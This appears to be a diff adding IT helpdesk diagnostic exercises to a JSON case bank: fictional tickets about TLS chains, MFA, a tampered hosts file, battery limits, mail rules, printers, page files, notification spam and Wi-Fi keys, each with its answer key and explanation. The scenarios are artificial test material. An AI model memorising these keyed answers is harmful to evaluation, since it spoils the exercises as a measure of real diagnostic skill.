+   "why": "The server sends only its own certificate and not the CA's intermediate that signed it. Browsers often hide this by using a cached intermediate or downloading it, but curl and many server applications don't. Installing the full chain file fixes it for everyone.",
+   "lesson": "Works in a browser but fails in curl with 'unable to get local issuer certificate'? Count the certificates the server sends. It must send the intermediate too.",
+   "topics": [
+    "TLS",
+    "Web servers"
+   ],
+   "near": {
+    "cert_expired": "The dates are fine. Look at how many certificates the server presents."
+   }
+  },
+  {
+   "id": "hd-0376",
+   "dx": "hdd_wrong_otp_entry",
+   "from": "Greta, Payroll",
+   "subj": "VPN keeps rejecting my six digits, I'm typing them correctly!",
+   "body": "The VPN accepts my password and then says the verification number is invalid. I've tried maybe ten times, always with a fresh number. It started after I got set up for the new payroll portal.",
+   "c": {
+    "change": "\"Payroll's vendor had me scan a QR square yesterday for their new portal. Same app on my phone.\"",
+    "clock": "Phone set to automatic time and within a second of NTP. VPN server the same.",
+    "ad": "Enabled, not locked, password valid. MFA method: authenticator app, registered 14 months ago, unchanged.",
+    "logs": "VPN gateway: user greta: primary authentication OK; secondary authentication failed: incorrect passcode (x10).",
+    "remote": "On a video call she opens the app. Two rows: 'Corp (greta@corp.example)' and 'Corp Payroll (greta@corp.example)'. She has been reading the second one."
+   },
+   "key": [
+    "remote",
+    "logs"
+   ],
+   "why": "The app now has two very similar entries, and Greta reads the number from the payroll portal's row. It is a valid number for a different service, so the VPN rejects it. The account, registration and clocks are all fine. Renaming the entries stops it happening again.",
+   "lesson": "Before resetting someone's MFA, have them show you which entry they're reading. Clear names in the app prevent repeat calls.",
+   "topics": [
+    "MFA",
+    "VPN"
+   ],
+   "near": {
+    "totp_clock": "Phone and server agree to the second. Is it the right number for this service?"
+   }
+  },
+  {
+   "id": "hd-0377",
+   "dx": "apa_hosts_file",
+   "set": "aplus",
+   "from": "Walk-in customer (bookkeeper)",
+   "subj": "Bank and antivirus sites won't open, everything else does",
+   "body": "My bank's website and the antivirus company's page both say 'can't be reached'. News, email and shopping all work. My tablet opens the bank fine at the same desk.",
+   "c": {
+    "symptom": "Two banking sites and three security vendors fail instantly in every browser with ERR_CONNECTION_REFUSED. All other sites load.",
+    "change": "\"I installed a free PDF converter about two weeks ago. I removed it again because it was rubbish.\"",
+    "ipconfig": "IPv4 192.168.1.42/24, gateway 192.168.1.1, DNS 192.168.1.1.\nnslookup www.bank.example → 203.0.113.80 (correct)\nping www.bank.example → Pinging www.bank.example [127.0.0.1]",
+    "av": "Full offline scan: 1 item quarantined, a leftover installer from the PDF converter. No active threats.",
+    "safemode": "Same sites fail in Safe Mode with Networking."
+   },
+   "key": [
+    "ipconfig",
+    "symptom"
+   ],
+   "why": "nslookup asks the DNS server directly and gets the right address, but ping, which uses the normal Windows lookup, gets 127.0.0.1. Something local is overriding DNS: the PDF converter's installer had added the bank and security sites to C:\\Windows\\System32\\drivers\\etc\\hosts. Removing those lines fixed it.",
+   "lesson": "If nslookup and ping disagree about a name, look at the hosts file: nslookup doesn't read it, but ping and browsers do.",
+   "topics": [
+    "Malware removal",
+    "Name resolution"
+   ],
+   "near": {
+    "dns_hijack": "The DNS server gives the right answer. What does Windows check before it asks DNS?"
+   }
+  },
+  {
+   "id": "hd-0378",
+   "dx": "apc_charge_limit",
+   "set": "aplus",
+   "from": "Sales rep",
+   "subj": "Laptop never gets past 80 percent, want a replacement under warranty",
+   "body": "My four-month-old laptop stops at 80% every single time, even plugged in overnight. I travel a lot and need the full day. I'd like the battery swapped before the warranty runs out.",
+   "c": {
+    "symptom": "Climbs normally to 80%, then the taskbar shows 'Plugged in, not charging'. Runs about 7 hours from there.",
+    "change": "\"I ran the manufacturer's assistant app when I got it and clicked through the recommendations.\"",
+    "msinfo": "powercfg /batteryreport: design capacity 57,000 mWh, full charge capacity 56,240 mWh, 61 cycles.",
+    "bios": "Primary battery charge configuration: 'Custom', start 75%, stop 80%.",
+    "swap": "A second known-good 65 W charger: stops at 80% as well."
+   },
+   "key": [
+    "bios",
+    "msinfo"
+   ],
+   "why": "The battery is nearly as good as new: 56,240 of 57,000 mWh. Charging stops at 80% because the manufacturer's app turned on a charge threshold to extend battery life, and the firmware enforces it. Set it to Standard before travelling, or leave it on when the laptop lives on a desk.",
+   "lesson": "A battery that always stops at the same round number is usually following a setting. Compare full charge capacity with design capacity before replacing it.",
+   "topics": [
+    "Mobile devices",
+    "Power"
+   ],
+   "near": {
+    "battery_worn": "Its full charge capacity is about 99% of the design figure. What tells it to stop?"
+   }
+  },
+  {
+   "id": "hd-0379",
+   "dx": "hdc_inbox_rule",
+   "from": "Omar, Procurement",
+   "subj": "Not receiving anything from one supplier",
+   "body": "Boxline say they've sent me four quotes this week and I have none of them. Everyone else's messages arrive. I've checked Junk twice. Is our filter eating them?",
+   "c": {
+    "when": "\"The last one I remember seeing was about ten days ago.\"",
+    "change": "\"I tidied up my folders last week because their marketing stuff was driving me mad. That's all.\"",
+    "logs": "Message trace, sender *@boxline.example, last 7 days: 4 messages, all status Delivered to omar's mailbox.",
+    "others": "\"My colleague Lena was copied on two of them and has both.\"",
+    "remote": "Outlook on the web > Settings > Mail > Rules: 'Boxline ads': if sender address includes 'boxline.example', move to 'Archive\\Newsletters' and mark as read. The folder holds the 4 quotes."
+   },
+   "key": [
+    "logs",
+    "remote"
+   ],
+   "why": "The trace shows all four were delivered, so the filter isn't involved. Omar's own rule, made to hide the supplier's marketing, matches the whole domain and files the quotes into a folder as already read.",
+   "lesson": "When a trace says Delivered but the user sees nothing, stop looking at the gateway and look inside the mailbox: rules, other folders, Focused/Other.",
+   "topics": [
+    "Email",
+    "Outlook"
+   ],
+   "near": {
+    "spam_content": "The trace says the messages reached the mailbox. What happened to them after that?"
+   }
+  },
+  {
+   "id": "hd-0380",
+   "dx": "apa_separation_pad",
+   "set": "aplus",
+   "from": "School office",
+   "subj": "Newsletter comes out with blank pages mixed in",
+   "body": "The little laser printer in the office grabs two or three at once, so we get blanks between the printed pages, and sometimes it stops completely. We've already tried a brand new ream.",
+   "c": {
+    "symptom": "Several sheets enter together from the cassette. Print quality on the sheets that get printed is perfect.",
+    "change": "\"Nothing. It's about six years old and has just been getting worse since autumn.\"",
+    "visual": "Pickup roller: rubber is grippy, replaced last year. The cork/rubber piece facing it in the cassette is shiny and has a groove worn into it.",
+    "swap": "Paper from another printer that feeds perfectly there: still pulls 2-3 sheets here. Single sheets through the manual slot always work."
+   },
+   "key": [
+    "visual",
+    "swap"
+   ],
+   "why": "The pickup roller pulls paper in, and the separation pad opposite it holds back everything except the top sheet. This pad is worn smooth, so extra sheets ride along with the first. Known-good paper behaves the same, which rules out the paper.",
+   "lesson": "No sheet feeds: suspect the pickup roller. Too many sheets feed: suspect the separation pad.",
+   "topics": [
+    "Printers",
+    "Laser maintenance"
+   ],
+   "near": {
+    "pickup_roller": "That part has good grip and does pull paper in. Which part is supposed to hold the other sheets back?"
+   }
+  },
+  {
+   "id": "hd-0381",
+   "dx": "hdb_pagefile",
+   "from": "Engineering",
+   "subj": "CAD closes with 'out of memory' on a machine with 32 GB",
+   "body": "Big assemblies crash with an out of memory message, although Task Manager says there are still about 9 GB free when it happens. My colleague opens the same files on the same model of workstation.",
+   "c": {
+    "change": "\"I followed a guide to free up space on my SSD last month. Deleted temp files, turned a few things off.\"",
+    "res": "RAM 32 GB, 22.8 GB in use. Committed: 31.6 / 31.8 GB. C: has 140 GB free.",
+    "logs": "Resource-Exhaustion-Detector Event 2004: Windows successfully diagnosed a low virtual memory condition. Top consumer: cad.exe.",
+    "remote": "System Properties > Advanced > Performance > Virtual memory: 'Automatically manage' is off, C: set to 'No paging file'.",
+    "others": "\"Only me. The identical workstation next to mine opens it. His commit limit shows 50 GB.\""
+   },
+   "key": [
+    "res",
+    "remote"
+   ],
+   "why": "Windows limits total committed memory to RAM plus page file. With the page file turned off, the limit is just under 32 GB. The CAD program reserves more than it actively uses, so it reaches the limit while some RAM is still free. Letting Windows manage the page file again fixes it.",
+   "lesson": "For 'out of memory' errors, compare Committed with its limit, not just free RAM. Disabling the page file lowers that limit.",
+   "topics": [
+    "Windows performance",
+    "Virtual memory"
+   ],
+   "near": {
+    "memory_leak": "Usage matches the size of the model and stays level. Look at the limit rather than the consumer."
+   }
+  },
+  {
+   "id": "hd-0382",
+   "dx": "apd_notification_spam",
+   "set": "aplus",
+   "from": "Retired teacher, walk-in",
+   "subj": "Virus messages slide in at the corner of the screen all day",
+   "body": "Little boxes keep appearing bottom right saying my PC has 5 viruses and my subscription ended. They come even when I'm only writing a letter. I haven't clicked any of them.",
+   "c": {
+    "symptom": "Toasts appear every few minutes. Small grey text on each one reads 'Google Chrome · news-daily-alerts.example'.",
+    "change": "\"A video page asked me to press Allow to prove I'm not a robot. That was last week.\"",
+    "av": "Full scan and offline scan: no threats found.",
+    "taskmgr": "Chrome runs in the background. No unknown processes, no unknown startup entries.",
+    "safemode": "Clean boot with all non-Microsoft services off: the boxes return as soon as Chrome is started."
+   },
+   "key": [
+    "symptom",
+    "change"
+   ],
+   "why": "The boxes are ordinary web notifications. Pressing Allow on the fake 'not a robot' page gave that site permission to send them, and Chrome delivers them even while the user works in something else. Nothing is infected; removing the site under Settings > Privacy and security > Site settings > Notifications stops them.",
+   "lesson": "Read the small print on a scary toast: if it names a browser and a website, revoke that site's permission before hunting for malware.",
+   "topics": [
+    "Browser security",
+    "Social engineering"
+   ],
+   "near": {
+    "browser_hijack": "The home page and search engine are untouched. What did the user agree to on that video page?"
+   }
+  },
+  {
+   "id": "hd-0383",
+   "dx": "wifi_password",
+   "from": "Reception, Harbour branch",
+   "subj": "Only my laptop refuses the office wireless since Monday",
+   "body": "My laptop just says 'Can't connect to this network' for the office wireless. My phone is on it and so is everybody else here. If I plug in the cable I'm fine.",
+   "c": {
+    "when": "\"I was on leave last week. It worked the Friday before.\"",
+    "chg": "Saturday: branch pre-shared key rotated on SSID HARBOUR-OFFICE. New key handed out to staff on site on Saturday.",
+    "others": "\"Everyone else typed in something new on Saturday, I think? I wasn't here.\"",
+    "logs": "WLAN-AutoConfig: connection to HARBOUR-OFFICE failed. Reason: The network security key is not correct / 4-way handshake failed. Signal quality 92%.",
+    "ipcfg": "Wired adapter: valid address, gateway and DNS from the corporate DHCP server. Wireless adapter: Media disconnected."
+   },
+   "key": [
+    "chg",
+    "logs"
+   ],
+   "why": "The branch changed its pre-shared key while this user was on leave. The laptop still has the old key saved and keeps offering it, so the 4-way handshake fails. Forgetting the network and entering the new key fixes it.",
+   "lesson": "One device fails on a network everybody else uses, with a strong signal: ask what was changed while that device was away, and forget and re-add the saved profile.",
+   "topics": [
+    "Wireless",
+    "Change management"
+   ],
+   "near": {
+    "wifi_driver": "The adapter sees the network at 92% signal and starts the handshake. What is the access point rejecting?"
    }
   }
  ]
